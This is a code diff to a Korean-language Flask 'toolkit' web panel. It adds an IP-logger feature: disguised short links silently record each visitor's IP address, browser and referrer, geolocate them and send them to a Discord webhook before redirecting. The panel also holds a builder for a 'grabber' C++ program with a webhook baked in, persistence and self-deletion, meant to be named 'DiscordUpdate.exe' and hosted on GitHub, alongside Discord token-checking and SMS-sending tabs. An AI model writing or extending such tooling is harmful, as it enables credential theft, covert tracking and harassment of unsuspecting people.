@@ -1,5 +1,4 @@
-
-from flask import Flask, request, jsonify, Response
+from flask import Flask, request, jsonify, Response, redirect
 import asyncio
 import aiohttp
 import hashlib
@@ -33,10 +32,9 @@ def next_rotate_seconds():
 
 
 def issue_session(scope):
-    k = secrets.token_hex(16)
     with SESSIONS_LOCK:
-        SESSIONS[k] = scope
-    return k
+        SESSIONS[scope] = secrets.token_hex(16)
+        return SESSIONS[scope]
 
 
 def check_auth(scope):
@@ -46,21 +44,20 @@ def check_auth(scope):
     if key == ADMIN_PASSWORD:
         return True
     with SESSIONS_LOCK:
-        sess = SESSIONS.get(key)
-    if sess == "admin":
-        return True
-    if scope in ("token", "text") and key == rotating_password(scope):
-        return True
-    return sess == scope
+        if SESSIONS.get("admin") == key:
+            return True
+        if SESSIONS.get(scope) == key:
+            return True
+    return False
 
 
 STATE = {
-    "sms_running": False, "sms_started_at": None, "sms_max_seconds": 0,
-    "sms_run_id": "",
+    "sms_running": False, "sms_started_at": None, "sms_max_seconds": 0, "sms_run_id": "",
     "sent": 0, "fail": 0, "logs": [], "log_cursor": 0,
     "wh_running": False, "wh_logs": [], "wh_cursor": 0,
     "nitro_running": False, "nitro_logs": [], "nitro_cursor": 0,
     "tok_running": False, "tok_logs": [], "tok_cursor": 0,
+    "ip_links": {}, "ip_hits": [], "ip_hits_total": 0, "ip_logs": [], "ip_hit_cursor": 0,
     "_loop": None,
 }
 LOCK = threading.Lock()
@@ -84,7 +81,7 @@ body{font-family:monospace;color:#f5e6ea;background:#050203;padding:6px;min-heig
 .dot.live{background:#ff1f3d;box-shadow:0 0 10px #ff1f3d;animation:pulse 1.3s infinite}
 @keyframes pulse{0%,100%{opacity:1}50%{opacity:.5}}
 .tabs{display:flex;background:#160a0e;border-bottom:1px solid #2a0a12;flex-wrap:wrap}
-.tab{flex:1;min-width:70px;text-align:center;padding:11px 4px;cursor:pointer;font-size:11px;font-weight:700;color:#6b3540}
+.tab{flex:1;min-width:60px;text-align:center;padding:11px 4px;cursor:pointer;font-size:11px;font-weight:700;color:#6b3540}
 .tab.active{color:#ff1f3d;border-bottom:2px solid #ff1f3d}
 .main{display:grid;grid-template-columns:1fr;padding:14px;gap:13px;overflow:hidden}
 @media(min-width:700px){.main{grid-template-columns:340px 1fr}}
@@ -122,6 +119,10 @@ button:disabled{opacity:.35;cursor:not-allowed}
 .modal-box h2{font-size:14px;margin-bottom:14px;color:#ff1f3d}
 .pw-display{background:#0a0406;border:1px solid #2a0a12;padding:10px;border-radius:6px;font-size:14px;color:#22c55e;letter-spacing:1px;margin-bottom:12px;word-break:break-all}
 .badge{display:inline-block;background:#160a0e;border:1px solid #3d0f1a;color:#22c55e;padding:3px 8px;border-radius:6px;font-size:10px;margin-bottom:8px}
+.link-item{border:1px solid #2a0a12;border-radius:6px;padding:7px;margin-bottom:6px;font-size:11px}
+.link-code{color:#ff1f3d;font-weight:700;margin-bottom:2px;word-break:break-all;cursor:pointer}
+.link-target{font-size:10px;color:#6b3540;word-break:break-all;margin-bottom:3px}
+.link-meta{font-size:10px;color:#a86b78}
 </style>
 </head>
 <body>
@@ -136,6 +137,7 @@ button:disabled{opacity:.35;cursor:not-allowed}
 <div class="tab" onclick="switchTab('nitro', event)">니트로</div>
 <div class="tab" onclick="switchTab('token', event)">토큰검사</div>
 <div class="tab" onclick="switchTab('grabber', event)">그랩퍼</div>
+<div class="tab" onclick="switchTab('iplog', event)">IP</div>
 <div class="tab" onclick="switchTab('admin', event)">관리자</div>
 </div>
 
@@ -284,6 +286,37 @@ button:disabled{opacity:.35;cursor:not-allowed}
 <div class="log" id="log-gb">
 준비 완료. 주소 넣고 "파일 만들기" 누르면 다운로드됨.
 </div>
+</div>
+</div>
+
+<div id="tab-iplog" class="main hidden">
+<div class="sidebar">
+<div>
+<div class="section-title">링크 만들기</div>
+<label class="field"><span>이동할 URL</span>
+<input type="text" id="ip_target" placeholder="https://example.com">
+</label>
+<label class="field"><span>알림 웹훅 (선택)</span>
+<input type="text" id="ip_webhook" placeholder="https://discord.com/api/webhooks/... (비워도 됨)">
+</label>
+<div class="btns-1">
+<button class="btn-start" onclick="ipCreate()">생성</button>
+</div>
+<div id="ip_result" style="font-size:11px;margin-top:10px;word-break:break-all"></div>
+</div>
+<div>
+<div class="section-title">링크 목록</div>
+<div id="ip_links" style="color:#a86b78">-</div>
+</div>
+<div class="stat tot" style="text-align:center;margin-top:6px"><div class="num" id="ip_total">0</div><div class="lbl">총 방문</div></div>
+<div class="btns">
+<button class="btn-start" onclick="ipPoll()">새로고침</button>
+<button class="btn-stop" onclick="clearLog('ip')">로그 지우기</button>
+</div>
+</div>
+<div class="content">
+<div class="log-bar"><span>IP Logger</span><button onclick="clearLog('ip')">지우기</button></div>
+<div class="log" id="log-ip">대기 중...</div>
 </div>
 </div>
 
@@ -478,7 +511,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 <script>
 var pendingScope = null;
 var pendingCallback = null;
-var smsPoll = null, whPoll = null, nitroPoll = null, tokPoll = null;
+var smsPoll = null, whPoll = null, nitroPoll = null, tokPoll = null, ipPollTimer = null;
 
 function isAdmin() {
   return !!localStorage.getItem('adminAuth');
@@ -526,12 +559,15 @@ function applyTab(id, ev) {
   document.querySelectorAll('.main').forEach(function(m) { m.classList.add('hidden'); });
   document.getElementById('tab-' + id).classList.remove('hidden');
   if (id === 'admin') loadAdmin();
+  if (id === 'iplog') { ipPoll(); if (ipPollTimer) clearInterval(ipPollTimer); ipPollTimer = setInterval(ipPoll, 3000); }
+  else if (ipPollTimer) { clearInterval(ipPollTimer); ipPollTimer = null; }
 }
 
 function switchTab(id, ev) {
   if (isAdmin()) { applyTab(id, ev); return; }
   if (id === 'sms' && !localStorage.getItem('textAuth')) { openPw('text', function(){ applyTab('sms', ev); }); return; }
   if ((id === 'token' || id === 'grabber') && !localStorage.getItem('tokenAuth')) { openPw('token', function(){ applyTab(id, ev); }); return; }
+  if (id === 'iplog' && !localStorage.getItem('adminAuth')) { openPw('admin', function(){ applyTab('iplog', ev); }); return; }
   if (id === 'admin' && !localStorage.getItem('adminAuth')) { openPw('admin', function(){ applyTab('admin', ev); }); return; }
   applyTab(id, ev);
 }
@@ -723,7 +759,7 @@ async function pollTok() {
 
 function buildGrabber() {
   var wh = document.getElementById('gb_wh').value.trim();
-  var name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\.exe$/i, '');
+  var name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\\.exe$/i, '');
   var persist = document.getElementById('gb_persist').checked;
   var selfdel = document.getElementById('gb_selfdel').checked;
   var st = document.getElementById('gb_status');
@@ -740,8 +776,8 @@ function buildGrabber() {
   src = src.split('__WEBHOOK_BYTES__').join(bytes.join(', '));
   src = src.split('__KEY__').join('0x' + key.toString(16).padStart(2, '0').toUpperCase());
   var defines = '';
-  if (persist) defines += '#define PERSIST 1\n';
-  if (selfdel) defines += '#define SELFDELETE 1\n';
+  if (persist) defines += '#define PERSIST 1\\n';
+  if (selfdel) defines += '#define SELFDELETE 1\\n';
   src = defines + src;
   var blob = new Blob([src], { type: 'text/plain' });
   var a = document.createElement('a');
@@ -753,6 +789,77 @@ function buildGrabber() {
   st.style.color = '#22c55e';
   st.textContent = '[+] grabber.cpp 다운로드 완료. 깃허브에 올려.';
   appendLog('gb', '[+] grabber.cpp 생성됨 (' + name + '.exe로 이름 바꿔)');
+}
+
+async function ipCreate() {
+  var data = {
+    target: document.getElementById('ip_target').value,
+    webhook: document.getElementById('ip_webhook').value
+  };
+  var res = await fetch('/api/iplog/create', {
+    method: 'POST',
+    headers: Object.assign({ 'Content-Type': 'application/json' }, authHeader('admin')),
+    body: JSON.stringify(data)
+  });
+  if (res.status === 401) {
+    localStorage.removeItem('adminAuth');
+    openPw('admin', function(){ applyTab('iplog'); });
+    return;
+  }
+  if (!res.ok) {
+    var j = await res.json().catch(function(){ return { error: '?' }; });
+    document.getElementById('ip_result').innerHTML = '<span style="color:#ff1f3d">[-] ' + j.error + '</span>';
+    return;
+  }
+  var j = await res.json();
+  document.getElementById('ip_result').innerHTML =
+    '<span style="color:#22c55e">[+] 생성됨</span><br>' +
+    '<span id="ip_copy_btn" style="color:#ff1f3d;cursor:pointer;word-break:break-all">' + j.short_url + '</span><br>' +
+    '<span style="color:#6b3540;font-size:10px">탭하면 복사됨</span>';
+  var cbtn = document.getElementById('ip_copy_btn');
+  if (cbtn) {
+    cbtn.onclick = function() {
+      navigator.clipboard.writeText(j.short_url);
+      cbtn.textContent = '복사됨!';
+    };
+  }
+  ipPoll();
+}
+
+async function ipPoll() {
+  try {
+    var res = await fetch('/api/iplog/status', { headers: authHeader('admin') });
+    if (res.status === 401) return;
+    var d = await res.json();
+    document.getElementById('ip_total').textContent = d.total;
+    (d.logs || []).forEach(function(m){ appendLog('ip', m); });
+    var rendered = '';
+    if (d.links && d.links.length > 0) {
+      d.links.forEach(function(l){
+        rendered += '<div class="link-item">' +
+          '<div class="link-code">/go/' + l.code + '</div>' +
+          '<div class="link-target">' + l.target + '</div>' +
+          '<div class="link-meta">방문: ' + l.hits + (l.webhook ? ' · 웹훅 ON' : '') + ' <button data-del="' + l.code + '" style="background:none;border:none;color:#ff1f3d;font-size:10px;padding:2px 4px;cursor:pointer">삭제</button></div>' +
+        '</div>';
+      });
+    } else {
+      rendered = '-';
+    }
+    var linksEl = document.getElementById('ip_links');
+    linksEl.innerHTML = rendered;
+    linksEl.querySelectorAll('[data-del]').forEach(function(b) {
+      b.onclick = function() { ipDelete(b.getAttribute('data-del')); };
+    });
+  } catch(e) {}
+}
+
+async function ipDelete(code) {
+  await fetch('/api/iplog/delete', {
+    method: 'POST',
+    headers: Object.assign({ 'Content-Type': 'application/json' }, authHeader('admin')),
+    body: JSON.stringify({ code: code })
+  });
+  ipPoll();
 }
 
 async function loadAdmin() {
@@ -835,6 +942,15 @@ def push_tok(msg):
             trim = len(STATE["tok_logs"]) - 300
             STATE["tok_logs"] = STATE["tok_logs"][-300:]
             STATE["tok_cursor"] = max(0, STATE["tok_cursor"] - trim)
+
+
+def push_ip(msg):
+    with LOCK:
+        STATE["ip_logs"].append(msg)
+        if len(STATE["ip_logs"]) > 300:
+            trim = len(STATE["ip_logs"]) - 300
+            STATE["ip_logs"] = STATE["ip_logs"][-300:]
+            STATE["ip_hit_cursor"] = max(0, STATE["ip_hit_cursor"] - trim)
 
 
 def split_phone(phone):
@@ -1167,6 +1283,46 @@ async def _tok_worker(tokens, billing):
         STATE["tok_running"] = False
 
 
+async def _process_ip_hit(hit, code, webhook_url):
+    ip = hit["ip"]
+    city, country, isp = "", "", ""
+    if not ip.startswith(("10.", "127.", "192.168.", "172.16.", "172.17.", "172.18.", "172.19.", "172.2", "172.30.", "172.31.")):
+        try:
+            async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=6)) as s:
+                async with s.get(f"https://ipapi.co/{ip}/json/", headers={"User-Agent": "Toolkit/1.0"}) as r:
+                    if r.status == 200:
+                        j = await r.json()
+                        city = j.get("city") or ""
+                        country = j.get("country_name") or ""
+                        isp = j.get("org") or ""
+        except Exception:
+            pass
+    with LOCK:
+        hit["city"] = city
+        hit["country"] = country
+        hit["isp"] = isp
+    loc = f"{city}, {country}".strip(", ") if (city or country) else "?"
+    if loc != "?":
+        push_ip(f"[~] {code} → {loc}")
+    if webhook_url:
+        try:
+            embed = {
+                "title": f"IP hit: /go/{code}",
+                "color": 0xff1f3d,
+                "fields": [
+                    {"name": "IP", "value": f"`{ip}`", "inline": True},
+                    {"name": "위치", "value": loc, "inline": True},
+                    {"name": "ISP", "value": isp or "?", "inline": True},
+                    {"name": "Referer", "value": hit["ref"][:200] or "-", "inline": False},
+                    {"name": "User-Agent", "value": hit["ua"][:300] or "-", "inline": False},
+                ],
+            }
+            async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=6)) as s:
+                await s.post(webhook_url, json={"embeds": [embed]})
+        except Exception:
+            pass
+
+
 @app.route("/")
 def index():
     return Response(HTML, content_type="text/html; charset=utf-8")
@@ -1174,7 +1330,36 @@ def index():
 
 @app.route("/api/health")
 def health():
-    return jsonify({"ok": True})
+    return jsonify({"ok": True, "links": len(STATE["ip_links"]), "hits": STATE["ip_hits_total"]})
+
+
+@app.route("/go/<code>")
+def go_redirect(code):
+    with LOCK:
+        link = STATE["ip_links"].get(code)
+        if not link:
+            return Response("<h1>404</h1><p>link not found</p>", content_type="text/html; charset=utf-8", status=404)
+        link_copy = dict(link)
+    xff = request.headers.get("X-Forwarded-For", "")
+    ip = (xff.split(",")[0].strip() if xff else "") or (request.remote_addr or "?")
+    ua = (request.headers.get("User-Agent") or "")[:300]
+    ref = (request.headers.get("Referer") or "")[:300]
+    hit = {"code": code, "ip": ip, "ua": ua, "ref": ref, "time": time.time(), "city": "", "country": "", "isp": ""}
+    with LOCK:
+        STATE["ip_hits"].append(hit)
+        STATE["ip_hits_total"] += 1
+        if len(STATE["ip_hits"]) > 2000:
+            trim = len(STATE["ip_hits"]) - 2000
+            STATE["ip_hits"] = STATE["ip_hits"][-2000:]
+        if code in STATE["ip_links"]:
+            STATE["ip_links"][code]["hits"] += 1
+    push_ip(f"[+] {code} | {ip} | {ua[:60] or '-'}")
+    wh = link_copy.get("webhook", "")
+    try:
+        asyncio.run_coroutine_threadsafe(_process_ip_hit(hit, code, wh), _get_loop())
+    except Exception:
+        pass
+    return redirect(link_copy["target"], code=302)
 
 
 @app.route("/api/auth/login", methods=["POST"])
@@ -1202,6 +1387,58 @@ def admin_passwords():
         "text": rotating_password("text"),
         "next_rotate_in": int(next_rotate_seconds()),
     })
+
+
+@app.route("/api/iplog/create", methods=["POST"])
+def iplog_create():
+    if not check_auth("admin"):
+        return jsonify({"error": "인증 필요"}), 401
+    data = request.get_json(silent=True) or {}
+    target = (data.get("target") or "").strip()
+    webhook = (data.get("webhook") or "").strip()
+    if not target.startswith(("http://", "https://")):
+        return jsonify({"error": "URL은 http(s)://로 시작해야 함"}), 400
+    if webhook and not webhook.startswith("https://discord.com/api/webhooks/"):
+        return jsonify({"error": "웹훅 URL 형식 틀림"}), 400
+    code = secrets.token_urlsafe(6)[:8]
+    with LOCK:
+        while code in STATE["ip_links"]:
+            code = secrets.token_urlsafe(6)[:8]
+        STATE["ip_links"][code] = {
+            "target": target,
+            "webhook": webhook,
+            "created": time.time(),
+            "hits": 0,
+        }
+    short = request.host_url.rstrip("/") + "/go/" + code
+    return jsonify({"code": code, "short_url": short})
+
+
+@app.route("/api/iplog/delete", methods=["POST"])
+def iplog_delete():
+    if not check_auth("admin"):
+        return jsonify({"error": "인증 필요"}), 401
+    data = request.get_json(silent=True) or {}
+    code = (data.get("code") or "").strip()
+    with LOCK:
+        STATE["ip_links"].pop(code, None)
+    return jsonify({"ok": True})
+
+
+@app.route("/api/iplog/status")
+def iplog_status():
+    if not check_auth("admin"):
+        return jsonify({"error": "인증 필요"}), 401
+    with LOCK:
+        cur = STATE["ip_hit_cursor"]
+        new = STATE["ip_logs"][cur:]
+        STATE["ip_hit_cursor"] = len(STATE["ip_logs"])
+        total = STATE["ip_hits_total"]
+        links = [
+            {"code": c, "target": v["target"][:120], "hits": v["hits"], "webhook": bool(v.get("webhook"))}
+            for c, v in STATE["ip_links"].items()
+        ]
+    return jsonify({"total": total, "logs": new, "links": links})
 
 
 @app.route("/api/sms/start", methods=["POST"])
